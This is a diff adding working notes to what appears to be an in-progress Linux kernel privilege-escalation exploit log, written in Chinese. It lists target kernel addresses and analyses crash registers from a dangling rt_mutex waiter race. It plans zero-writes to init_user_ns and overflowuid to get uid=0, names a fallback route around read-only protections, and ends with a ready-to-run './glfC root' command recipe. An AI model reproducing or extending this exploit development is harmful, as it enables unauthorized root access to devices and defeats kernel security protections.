@@ -3059,3 +3059,46 @@ G12_TAGS=1（整个缓冲按 0xAA…|k*8 填） + G12_FLOCK_SB=0x3c60 + G12_PI_D
    · x13 = 0xAA…|kk ⇒ **直接给出 lk+0x20 在缓冲里的真实字节偏移**（kk）
    · 据此修正 STAMP_OFF 低区（或干脆把 lk 挪到高区 0xa0，那里映射已确认）
 ```
+
+## A219–A221（round 1048 续）
+
+### A219 可写目标候选（vmlinux 里读到的初值）
+```
+init_user_ns = 0xffffff800ac3c800   [0] = 0x00000001  ← uid_map.nr_extents = 1
+overflowuid  = 0xffffff800ac3cd00   [0] = 0x0000fffe  ← 65534（不是 0）
+modprobe_path= 0xffffff800ac3ded0 ; core_pattern = 0xffffff800ac70238
+init_cred    = 0xffffff800a4e50d0  ← **与 selinux_enforcing 同页（RKP 只读）**
+⇒ "getuid()==0" 路线需要两次零写：*(init_user_ns+0)=0 且 *(overflowuid)=0
+   （from_kuid → nr_extents==0 ⇒ 返回 -1 ⇒ munged 回落到 overflowuid=0）
+新增开关 G12_LM2：假锁放 buf+0xd0 时 leftmost@lk+0x18 = buf+0xe8(=STAMP_OFF(0x68)) = &waiter
+```
+
+### A220 目标=init_user_ns 的一次尝试（KP1615）——链走了"另一个"悬垂 waiter
+```
+配置：R1_PC=0xffffff800ac3c7f8（parent=init_user_ns-8）、R1_RIGHT=0、
+      FLOCK_SB=0x3d30、PI_DUP、LM2、WALK_SCHED、SKIP_TRIGGER
+KP1615: pc : rt_mutex_adjust_prio_chain+0x838/0x858（BUG 簇）  lr : +0x2d4
+        x0 : 0x1  x1 : 0x0
+⇒ [5] 的 lock **不是**我们写的 base+0x3d30（x0=1）⇒ 这次链遍历的不是我们涂过的 waiter
+```
+
+### A221 ★ 为什么"时好时坏"：舞台里 T1/T2/H_B 各自都会留下悬垂 waiter
+```
+run_stage 默认创建 H/T1/T2/W/H_B；T1 阻塞 M1、T2 阻塞 M2、H_B 阻塞 Bf，
+每个 task_blocks_on_rt_mutex 都可能因 A117 的触发而留下悬垂 pi_blocked_on
+⇒ 链 walk 到哪一个是不确定的（KP1613 成功、KP1615 失败即此故）
+⇒ **下一步必须用 G12_MIN_TOPOLOGY=1**（代码已内置："只保留 W + H_B"），把悬垂收敛到唯一一个
+```
+
+### 下一轮（固定配方，先复现 KP1613 的成功，再换目标）
+```
+./glfC root  +
+  G12_MIN_TOPOLOGY=1 \
+  G12_FLOCK_SB=0x3c60 G12_PI_DUP=1 G12_LM_SELF=1 \      ← KP1613 成功的那套（lk=buf，owner/rb_root 清零）
+  G12_R1_PC=0xffffff800ac3c7f8 G12_R1_RIGHT=0 \         ← 目标 init_user_ns（第一次零写）
+  G12_TASK_FROM_CUR=1 G12_TASK_ONLY30=1 \
+  G12_WALK_SCHED=1 G12_SKIP_TRIGGER=1 G12_R1ONLY=1
+期望：无 RO 故障（页面可写）⇒ 设备存活 ⇒ 再跑一把目标 overflowuid(0xffffff800ac3ccf8)
+     ⇒ `id` 应显示 uid=0（判据 B）
+若 init_user_ns 页也报 "write to read-only memory" ⇒ .data 整体只读，转 PTE/cred 路线
+```
